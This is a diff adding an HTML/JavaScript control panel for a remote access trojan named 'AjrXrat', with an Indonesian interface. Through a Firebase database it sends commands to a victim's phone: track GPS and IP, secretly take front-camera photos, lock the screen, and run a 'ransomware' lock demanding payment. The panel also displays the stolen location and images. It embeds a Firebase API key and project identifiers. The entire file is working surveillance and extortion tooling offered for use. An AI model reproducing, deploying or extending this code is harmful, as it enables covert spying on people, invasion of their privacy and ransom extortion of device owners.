@@ -1,0 +1,318 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AJRXRAT CONTROL | BY AJRX TEAM</title>
+    <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-database-compat.js"></script>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: linear-gradient(135deg, #0a0a0a 0%, #1a1a2e 100%);
+            font-family: 'Segoe UI', sans-serif;
+            padding: 20px;
+            min-height: 100vh;
+        }
+        .container { max-width: 700px; margin: 0 auto; }
+        .header {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            border-radius: 20px;
+            padding: 20px;
+            margin-bottom: 20px;
+            text-align: center;
+            color: white;
+        }
+        .status-badge {
+            display: inline-block;
+            padding: 5px 15px;
+            border-radius: 20px;
+            font-size: 12px;
+            margin-top: 10px;
+        }
+        .online { background: #00ff88; color: #000; }
+        .offline { background: #ff4444; color: #fff; }
+        .stats {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 15px;
+            margin-bottom: 20px;
+        }
+        .stat-card {
+            background: rgba(255,255,255,0.1);
+            backdrop-filter: blur(10px);
+            border-radius: 15px;
+            padding: 15px;
+            text-align: center;
+            color: white;
+        }
+        .stat-card .value { font-size: 28px; font-weight: bold; color: #667eea; }
+        .stat-card .label { font-size: 11px; opacity: 0.7; margin-top: 5px; }
+        .control-grid {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 15px;
+            margin-bottom: 20px;
+        }
+        .control-btn {
+            background: rgba(255,255,255,0.1);
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(255,255,255,0.2);
+            border-radius: 15px;
+            padding: 20px;
+            text-align: center;
+            cursor: pointer;
+            transition: all 0.3s;
+            color: white;
+        }
+        .control-btn:hover { transform: scale(1.02); background: rgba(255,255,255,0.2); }
+        .control-btn.danger { border-color: #ff4444; }
+        .control-btn.warning { border-color: #ffaa00; }
+        .control-btn .emoji { font-size: 40px; margin-bottom: 10px; }
+        .control-btn .title { font-size: 14px; font-weight: bold; }
+        .control-btn .desc { font-size: 10px; opacity: 0.6; margin-top: 5px; }
+        .log-panel {
+            background: rgba(0,0,0,0.5);
+            border-radius: 15px;
+            padding: 15px;
+            margin-bottom: 20px;
+        }
+        .log-panel h3 { color: white; font-size: 14px; margin-bottom: 10px; }
+        .log-content {
+            height: 200px;
+            overflow-y: auto;
+            font-size: 11px;
+            font-family: monospace;
+        }
+        .log-entry { padding: 5px; border-bottom: 1px solid rgba(255,255,255,0.1); color: #aaa; }
+        .log-entry.success { color: #00ff88; }
+        .log-entry.error { color: #ff4444; }
+        .target-info {
+            background: rgba(0,0,0,0.5);
+            border-radius: 15px;
+            padding: 15px;
+            margin-bottom: 20px;
+            color: white;
+        }
+        .info-row {
+            display: flex;
+            justify-content: space-between;
+            padding: 8px 0;
+            border-bottom: 1px solid rgba(255,255,255,0.1);
+            font-size: 12px;
+        }
+        .modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.9);
+            z-index: 1000;
+            justify-content: center;
+            align-items: center;
+        }
+        .modal-content {
+            background: #1a1a2e;
+            border-radius: 20px;
+            padding: 20px;
+            max-width: 90%;
+        }
+        .modal img { max-width: 100%; border-radius: 10px; }
+        .close-modal {
+            background: #ff4444;
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 10px;
+            margin-top: 10px;
+            cursor: pointer;
+        }
+        .input-group {
+            display: flex;
+            gap: 10px;
+            margin-top: 10px;
+        }
+        .input-group input {
+            flex: 1;
+            padding: 10px;
+            background: rgba(255,255,255,0.1);
+            border: 1px solid rgba(255,255,255,0.2);
+            border-radius: 10px;
+            color: white;
+        }
+        .input-group button {
+            padding: 10px 15px;
+            background: #667eea;
+            border: none;
+            border-radius: 10px;
+            color: white;
+            cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>🔥AjrXrat CONTROL 🔥</h1>
+            <div>Owner: @AlzzxNotDevv👑</div>
+            <div id="targetStatus" class="status-badge offline">● MENUNGGU TARGET</div>
+        </div>
+
+        <div class="stats">
+            <div class="stat-card"><div class="value" id="cmdCount">0</div><div class="label">Commands</div></div>
+            <div class="stat-card"><div class="value" id="responseCount">0</div><div class="label">Responses</div></div>
+            <div class="stat-card"><div class="value" id="lastSeen">-</div><div class="label">Last Seen</div></div>
+        </div>
+
+        <div class="target-info">
+            <h3>🎯 TARGET INFO</h3>
+            <div class="info-row"><span>Device:</span><span id="deviceInfo">-</span></div>
+            <div class="info-row"><span>IP & Lokasi:</span><span id="locationInfo">-</span></div>
+            <div class="info-row"><span>Browser:</span><span id="browserInfo">-</span></div>
+        </div>
+
+        <div class="control-grid">
+            <div class="control-btn warning" onclick="sendCommand('flashlight_on')">
+                <div class="emoji">🔦</div><div class="title">Hidupkan Senter</div><div class="desc">Nyalakan lampu HP target</div>
+            </div>
+            <div class="control-btn warning" onclick="sendCommand('flashlight_off')">
+                <div class="emoji">🔦❌</div><div class="title">Matikan Senter</div><div class="desc">Matikan lampu</div>
+            </div>
+            <div class="control-btn danger" onclick="sendCommand('ransomware')">
+                <div class="emoji">💰💀</div><div class="title">Ransomware Lock</div><div class="desc">Kunci layar + minta tebusan</div>
+            </div>
+            <div class="control-btn" onclick="showNotifForm()">
+                <div class="emoji">🔔</div><div class="title">Kirim Notifikasi</div><div class="desc">Push notifikasi ke target</div>
+            </div>
+            <div class="control-btn" onclick="sendCommand('location')">
+                <div class="emoji">📍</div><div class="title">Lacak Lokasi</div><div class="desc">GPS + IP Address</div>
+            </div>
+            <div class="control-btn" onclick="sendCommand('frontcam')">
+                <div class="emoji">📸</div><div class="title">Foto Muka</div><div class="desc">Ambil foto via kamera depan</div>
+            </div>
+            <div class="control-btn" onclick="sendCommand('lockscreen')">
+                <div class="emoji">🔒</div><div class="title">Lock Screen</div><div class="desc">Kunci layar target</div>
+            </div>
+            <div class="control-btn" onclick="sendCommand('vibrate')">
+                <div class="emoji">📳</div><div class="title">Getar HP</div><div class="desc">Vibrate device</div>
+            </div>
+        </div>
+
+        <div id="notifForm" style="display:none; background:rgba(0,0,0,0.8); border-radius:15px; padding:15px; margin-bottom:20px;">
+            <h3 style="color:white;">✉️ Kirim Notifikasi</h3>
+            <input type="text" id="notifTitle" placeholder="Judul" style="width:100%; padding:10px; margin:10px 0; border-radius:10px;">
+            <input type="text" id="notifBody" placeholder="Isi pesan" style="width:100%; padding:10px; margin:10px 0; border-radius:10px;">
+            <button onclick="sendNotifikasi()" style="background:#667eea; color:white; padding:10px; border:none; border-radius:10px;">Kirim</button>
+            <button onclick="document.getElementById('notifForm').style.display='none'" style="background:#ff4444; color:white; padding:10px; border:none; border-radius:10px;">Tutup</button>
+        </div>
+
+        <div class="log-panel">
+            <h3>📋 ACTIVITY LOG</h3>
+            <div class="log-content" id="logContent">
+                <div class="log-entry">[>] Firebase connecting...</div>
+            </div>
+        </div>
+    </div>
+
+    <div id="imageModal" class="modal"><div class="modal-content"><img id="modalImage" src=""><button class="close-modal" onclick="closeModal()">Close</button></div></div>
+
+    <script>
+        // 🔥 FIREBASE CONFIG LU
+        const firebaseConfig = {
+            apiKey: "AIzaSyD8p48Vg2DoWRycAg817FGWzJ2YLh6xsGA",
+            authDomain: "rats-9020c.firebaseapp.com",
+            databaseURL: "https://rats-9020c-default-rtdb.asia-southeast1.firebasedatabase.app/",
+            projectId: "rats-9020c",
+            storageBucket: "rats-9020c.firebasestorage.app",
+            messagingSenderId: "300945222958",
+            appId: "1:300945222958:web:56a9789499f9fdc56f9ebf"
+        };
+
+        firebase.initializeApp(firebaseConfig);
+        const database = firebase.database();
+
+        let targetId = "target_xrat";
+        let cmdCount = 0, responseCount = 0;
+
+        function addLog(msg, type='info') {
+            const log = document.getElementById('logContent');
+            const entry = document.createElement('div');
+            entry.className = `log-entry ${type}`;
+            entry.innerHTML = `[${new Date().toLocaleTimeString()}] ${msg}`;
+            log.appendChild(entry);
+            log.scrollTop = log.scrollHeight;
+        }
+
+        function updateStats() {
+            document.getElementById('cmdCount').innerText = cmdCount;
+            document.getElementById('responseCount').innerText = responseCount;
+            document.getElementById('lastSeen').innerText = new Date().toLocaleTimeString();
+        }
+
+        async function sendCommand(command, data = null) {
+            cmdCount++;
+            updateStats();
+            addLog(`[CMD] ${command}`, 'info');
+
+            const commandData = { command: command, data: data, timestamp: Date.now() };
+            await database.ref(`commands/${targetId}`).set(commandData);
+            addLog(`✓ Command "${command}" terkirim`, 'success');
+            setTimeout(() => database.ref(`commands/${targetId}`).remove(), 10000);
+        }
+
+        function sendNotifikasi() {
+            const title = document.getElementById('notifTitle').value || 'Peringatan!';
+            const body = document.getElementById('notifBody').value || 'Perhatian!';
+            sendCommand('notifikasi', { title: title, body: body });
+            document.getElementById('notifForm').style.display = 'none';
+            document.getElementById('notifTitle').value = '';
+            document.getElementById('notifBody').value = '';
+        }
+
+        function showNotifForm() {
+            document.getElementById('notifForm').style.display = 'block';
+        }
+
+        // Listen responses
+        database.ref(`responses/${targetId}`).on('value', (snapshot) => {
+            const res = snapshot.val();
+            if (res) {
+                responseCount++;
+                updateStats();
+                addLog(`[RESPONSE] ${res.command}: ${res.status}`, res.status === 'success' ? 'success' : 'error');
+                
+                if (res.command === 'location' && res.data) {
+                    document.getElementById('locationInfo').innerHTML = `${res.data.lat}, ${res.data.lng} | IP: ${res.data.ip || '-'}`;
+                }
+                if (res.command === 'device_info' && res.data) {
+                    document.getElementById('deviceInfo').innerHTML = res.data.userAgent?.substring(0,50) || '-';
+                    document.getElementById('browserInfo').innerHTML = res.data.platform || '-';
+                }
+                if (res.command === 'frontcam' && res.image) {
+                    document.getElementById('modalImage').src = res.image;
+                    document.getElementById('imageModal').style.display = 'flex';
+                }
+                database.ref(`responses/${targetId}`).remove();
+            }
+        });
+
+        database.ref(`targets/${targetId}/online`).on('value', (snap) => {
+            const isOnline = snap.val();
+            const el = document.getElementById('targetStatus');
+            if (isOnline) {
+                el.className = 'status-badge online';
+                el.innerHTML = '● TARGET ONLINE';
+                addLog('[+] Target connected!', 'success');
+            } else {
+                el.className = 'status-badge offline';
+                el.innerHTML = '● TARGET OFFLINE';
+            }
+        });
+
+        addLog('[✓] Firebase connected!', 'success');
+        function closeModal() { document.getElementById('imageModal').style.display = 'none'; }
+    </script>
+</body>
+</html>
